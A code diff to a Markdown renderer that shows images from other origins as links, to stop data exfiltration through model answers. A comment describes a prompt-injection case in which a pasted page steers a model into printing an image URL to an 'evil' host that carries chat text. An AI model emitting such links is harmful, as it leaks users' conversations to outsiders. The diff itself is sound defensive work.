@@ -27,6 +27,11 @@ const safeUrl = (href, { image = false } = {}) => {
   return ''
 }
 
+const sameOrigin = (src) => {
+  if (/^data:/i.test(src)) return true
+  try { return new URL(src, window.location.href).origin === window.location.origin } catch { return false }
+}
+
 // Markdown here can come from model answers (Samples page), so raw HTML is never passed through:
 // it is shown as text. Links open in a new tab without referrer/opener.
 marked.use({
@@ -45,6 +50,13 @@ marked.use({
     image(token) {
       const src = safeUrl(token.href, { image: true })
       if (!src) return escapeHtml(token.text)
+      // A picture from another site is shown as a link, not loaded. A model answer steered by a
+      // pasted page could print ![](https://evil/?d=<chat text>) and the browser would send that
+      // text out by itself (security audit 2026-12-09). Inline data: pictures and our own load.
+      if (!sameOrigin(src)) {
+        const label = escapeHtml(token.text || src)
+        return `<a href="${escapeHtml(src)}" target="_blank" rel="nofollow noopener noreferrer">${label}</a>`
+      }
       return `<img src="${escapeHtml(src)}" alt="${escapeHtml(token.text)}" loading="lazy">`
     },
     code(token) {
